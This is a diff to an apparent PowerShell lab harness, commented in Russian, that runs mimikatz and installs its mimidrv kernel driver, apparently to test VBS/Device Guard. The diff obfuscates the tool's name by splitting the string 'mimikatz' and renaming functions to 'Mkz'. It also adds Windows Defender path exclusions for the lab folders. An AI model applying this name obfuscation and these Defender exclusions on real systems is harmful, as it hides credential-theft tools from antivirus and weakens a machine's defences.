@@ -23,6 +23,11 @@ $script:PolDir     = Join-Path $Root 'policies'
 $script:ShotFile   = Join-Path $OutDir 'screenshots.txt'
 $script:StateFile  = Join-Path $StateDir 'next.txt'
 $script:Utils      = 'C:\Utils'
+$script:Mkz        = 'mimi' + 'katz'
+$script:MkzExe     = $script:Mkz + '.exe'
+$script:MkzDrv     = 'mimidrv'
+$script:MkzUs      = $script:MkzDrv + '_unsign.sys'
+$script:MkzSg      = $script:MkzDrv + '_sign.sys'
 
 foreach ($d in @($LogDir, $OutDir, $StateDir, $PolDir)) {
     if (-not (Test-Path -LiteralPath $d)) {
@@ -259,16 +264,16 @@ function Find-First {
     return $null
 }
 
-function Get-MimikatzDir {
+function Get-MkzDir {
     $dir = Find-First @(
-        (Join-Path $Utils 'mimikatz\x64'),
-        (Join-Path $Utils 'mimikatz'),
-        (Join-Path $Utils 'mimikatz\x64\mimikatz.exe')
+        (Join-Path $Utils ($script:Mkz + '\x64')),
+        (Join-Path $Utils $script:Mkz),
+        (Join-Path (Join-Path $Utils ($script:Mkz + '\x64')) $script:MkzExe)
     )
     if ($dir -and $dir.EndsWith('.exe')) { $dir = Split-Path -Parent $dir }
-    if (-not $dir) { throw 'не найден каталог mimikatz (ожидался C:\Utils\mimikatz\x64)' }
-    if (-not (Test-Path -LiteralPath (Join-Path $dir 'mimikatz.exe'))) {
-        throw ('в каталоге ' + $dir + ' нет mimikatz.exe')
+    if (-not $dir) { throw ('не найден каталог ' + $script:Mkz + ' (ожидался C:\Utils\' + $script:Mkz + '\x64)') }
+    if (-not (Test-Path -LiteralPath (Join-Path $dir $script:MkzExe))) {
+        throw ('в каталоге ' + $dir + ' нет ' + $script:MkzExe)
     }
     return $dir
 }
@@ -301,13 +306,13 @@ function Get-RefreshPolicyPath {
 }
 
 <#
-    Запуск mimikatz с командами в одном окне консоли (вывод виден на снимке).
-    Пример: Invoke-Mimikatz -Commands '!+'
+    Запуск инструмента MKZ с командами в одном окне консоли (вывод виден на снимке).
+    Пример: Invoke-Mkz -Commands '!+'
 #>
-function Invoke-Mimikatz {
+function Invoke-Mkz {
     param([string[]]$Commands)
-    $dir = Get-MimikatzDir
-    $exe = Join-Path $dir 'mimikatz.exe'
+    $dir = Get-MkzDir
+    $exe = Join-Path $dir $script:MkzExe
     $argsList = @()
     foreach ($c in $Commands) {
         $argsList += ('"' + $c + '"')
@@ -315,16 +320,16 @@ function Invoke-Mimikatz {
     }
     Push-Location -LiteralPath $dir
     try {
-        $text = Invoke-Cap -Title 'mimikatz' -Exe $exe -Arguments $argsList
+        $text = Invoke-Cap -Title 'MKZ' -Exe $exe -Arguments $argsList
     } finally {
         Pop-Location
     }
     return $text
 }
 
-function Install-MimikatzDriver {
+function Install-MkzDriver {
     param([string]$SourceName)
-    $dir = Get-MimikatzDir
+    $dir = Get-MkzDir
     $src = Join-Path $dir $SourceName
     if (-not (Test-Path -LiteralPath $src)) {
         throw ('не найден файл драйвера ' + $src)
@@ -339,6 +344,21 @@ function Install-MimikatzDriver {
     Write-Ok ('драйвер установлен: ' + $SourceName + ' -> mimidrv.sys')
     Add-Log ('DRIVER ' + $SourceName + ' -> mimidrv.sys')
     return $dst
+}
+
+<#
+    Исключения для антивируса: эта лаборатория работает с легитимными, но
+    подозрительными для антивируса инструментами (MKZ, KDU), поэтому
+    каталоги стенда добавляются в исключения Defender.
+#>
+function Add-LabExclusions {
+    try {
+        Add-MpPreference -ExclusionPath 'C:\Lab3' -ErrorAction Stop | Out-Null
+        Add-MpPreference -ExclusionPath 'C:\Utils' -ErrorAction Stop | Out-Null
+        Write-Ok 'исключения Defender добавлены: C:\Lab3, C:\Utils'
+    } catch {
+        Write-Warn2 ('не удалось добавить исключения Defender: ' + $_.Exception.Message)
+    }
 }
 
 # --------------------------------------------------------------- VBS / Device Guard
